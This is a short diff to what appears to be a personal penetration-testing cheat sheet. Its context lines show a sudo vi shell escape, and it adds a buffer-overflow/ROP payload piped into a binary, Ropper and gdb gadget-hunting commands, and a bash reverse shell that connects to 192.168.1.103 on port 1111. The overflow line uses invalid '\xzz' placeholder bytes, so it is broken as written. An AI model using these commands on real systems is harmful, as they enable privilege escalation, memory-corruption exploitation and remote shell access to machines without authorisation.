@@ -21,3 +21,13 @@ sudo /usr/bin/vi -> :!bash
 --------------------------
 
 Wappalyzer/subfinder/aquatone/antigen
+
+--------------------------
+
+cat <(python -c 'print "A"*112+"/bin/sh\x00"+"\xzz\xzz\xzz"+"\x00"*5+"\xzz\xzz\xzz"+"\x00"*5+"C"*8+"D"*8+"\xzz\xzz\xzz"+"\x00"*5') - | ./myapp
+Ropper/Ropper.py --file myapp | grep ""
+gdb > disas all or disas main or disas xxxx
+
+--------------------------
+
+0<&121-;exec 121<>/dev/tcp/192.168.1.103/1111;sh <&121 >&121 2>&121>
